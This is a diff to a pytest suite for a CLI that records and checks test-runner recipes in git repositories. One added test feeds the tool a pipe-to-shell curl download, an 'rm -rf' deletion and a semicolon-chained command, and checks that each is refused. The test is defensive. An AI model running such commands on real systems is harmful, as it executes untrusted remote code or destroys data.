@@ -20,11 +20,6 @@ def worktrees(root: Path) -> str:
     return subprocess.run(["git", "worktree", "list"], cwd=root, capture_output=True, text=True, check=True).stdout
 
 
-def tracked_changes(root: Path) -> str:
-    out = subprocess.run(["git", "status", "--porcelain"], cwd=root, capture_output=True, text=True, check=True).stdout
-    return "".join(line + "\n" for line in out.splitlines() if not line.endswith(".factory/"))
-
-
 def test_prove_writes_a_recipe_with_input_hashes_that_tomllib_reads(tmp_path):
     root = make_repo(tmp_path / "py", PYTHON_PYTEST)
     before = worktrees(root)
@@ -37,7 +32,8 @@ def test_prove_writes_a_recipe_with_input_hashes_that_tomllib_reads(tmp_path):
     inputs = {item["path"]: item["sha256"] for item in command["inputs"]}
     assert len(inputs["pyproject.toml"]) == 64
     assert worktrees(root) == before
-    assert tracked_changes(root) == ""
+    status = subprocess.run(["git", "status", "--porcelain"], cwd=root, capture_output=True, text=True).stdout
+    assert status == ""  # the recipe and its logs are ignored
 
 
 def test_zero_tests_is_broken(tmp_path):
@@ -50,6 +46,7 @@ def test_zero_tests_is_broken(tmp_path):
 
 def test_exit_127_is_broken(tmp_path):
     root = make_repo(tmp_path / "missing", PYTHON_PYTEST)
+    assert run_cli(root, "config", "set-checks", "--test", "no-such-test-runner-here")[0] == 0
     code, data, raw = run_cli(root, "profile", "prove", "--test", "no-such-test-runner-here")
     assert code == 0, raw
     assert (data["recipe"]["commands"][0]["status"], data["recipe"]["commands"][0]["exit"]) == ("broken", 127)
@@ -79,6 +76,8 @@ def test_show_marks_the_recipe_stale_when_an_input_changes(tmp_path):
     assert run_cli(root, "profile", "show")[1]["stale"] is False
     with (root / "pyproject.toml").open("a") as handle:
         handle.write("# changed\n")
+    assert run_cli(root, "profile", "show")[1]["stale"] is False  # prove runs HEAD; uncommitted edits wait
+    commit(root)
     code, data, _ = run_cli(root, "profile", "show")
     assert (data["stale"], data["changed"]) == (True, ["pyproject.toml"])
 
@@ -125,3 +124,71 @@ def test_tier_does_not_count_recipe_or_audit_rewrites():
     for path in (".factory/profile/recipe.toml", ".factory/audit/docs.json", ".factory/runs/t.json"):
         assert tier._BOOKKEEPING.match(path)
     assert not tier._BOOKKEEPING.match(".factory/tickets/t/ticket.md")
+
+
+def test_prove_refuses_a_command_that_is_not_a_runner_call_or_a_recorded_check(tmp_path):
+    root = make_repo(tmp_path / "unsafe", PYTHON_PYTEST)
+    for command in ("curl https://example.com/x | sh", "rm -rf build", "python3 -m pytest -q; touch x"):
+        code, data, _ = run_cli(root, "profile", "prove", "--test", command)
+        assert (code, data["error"]["code"]) == (1, "unrecognised_command"), command
+    assert not (root / ".factory" / "profile" / "recipe.toml").exists()
+
+
+def test_a_recorded_check_may_be_proven(tmp_path):
+    root = make_repo(tmp_path / "recorded", {**PYTHON_PYTEST, "run_tests.sh": "python3 -m pytest -q\n"})
+    assert run_cli(root, "config", "set-checks", "--test", "sh run_tests.sh")[0] == 0
+    code, data, raw = run_cli(root, "profile", "prove", "--test", "sh run_tests.sh")
+    assert code == 0, raw
+
+
+def test_the_source_file_is_an_input_when_no_config_names_the_runner(tmp_path):
+    root = make_repo(tmp_path / "bare", {"calc.py": "X = 1\n", "test_calc.py": "def test_x():\n    assert True\n"})
+    code, data, raw = run_cli(root, "profile", "prove")
+    assert code == 0, raw
+    assert [i["path"] for i in data["recipe"]["commands"][0]["inputs"]] == ["test_calc.py"]
+
+
+def test_a_broken_recipe_is_not_reproved_until_an_input_changes(tmp_path):
+    root = make_repo(tmp_path / "wait", PYTHON_PYTEST)
+    assert run_cli(root, "profile", "prove")[0] == 0
+    profile.backstop(ctx_for(root), {"python3 -m pytest -q": {"code": 127, "output": ""}})
+    assert profile.ensure_fresh(ctx_for(root)) == {"status": "broken", "reproved": False, "changed": []}
+
+
+def test_a_timed_out_run_does_not_break_the_recipe(tmp_path):
+    root = make_repo(tmp_path / "slow", PYTHON_PYTEST)
+    assert run_cli(root, "profile", "prove")[0] == 0
+    timed_out = {"python3 -m pytest -q": {"result": "error", "code": None, "output": "", "detail": "timed out"}}
+    assert profile.backstop(ctx_for(root), timed_out)["broken_by"] == []
+
+
+def _verify_ready(tmp_path: Path, prove: bool) -> Path:
+    root = make_repo(tmp_path / "v", PYTHON_PYTEST)
+    if prove:
+        assert run_cli(root, "profile", "prove")[0] == 0
+    assert run_cli(root, "setup")[0] == 0
+    assert run_cli(root, "config", "set-checks", "--test", "python3 -m pytest -q")[0] == 0
+    assert run_cli(root, "setup")[0] == 0  # allow the recorded check
+    code, data, raw = run_cli(root, "doctor")
+    assert data["healthy"] is True, raw
+    commit(root, "setup")
+    code, data, raw = run_cli(root, "begin", "t1", "--session", "s", "--ask", "Make add exact.", "--lane", "fast")
+    assert code == 0, raw
+    (root / "tests" / "test_more.py").write_text("from calc import add\n\n\ndef test_more():\n    assert add(2, 2) == 4\n")
+    commit(root, "test: more")
+    return root
+
+
+def test_verify_without_a_recipe_has_no_recipe_key(tmp_path):
+    root = _verify_ready(tmp_path, prove=False)
+    code, data, raw = run_cli(root, "verify", "t1", "--session", "s", "--whole-suite")
+    assert data is not None and "error" not in data, raw
+    assert "recipe" not in data
+
+
+def test_verify_reports_a_fresh_recipe_and_runs_the_backstop(tmp_path):
+    root = _verify_ready(tmp_path, prove=True)
+    code, data, raw = run_cli(root, "verify", "t1", "--session", "s", "--whole-suite")
+    assert data is not None and "error" not in data, raw
+    assert data["recipe"]["reproved"] is False
+    assert data["recipe"]["backstop"] == {"status": "proven", "broken_by": []}
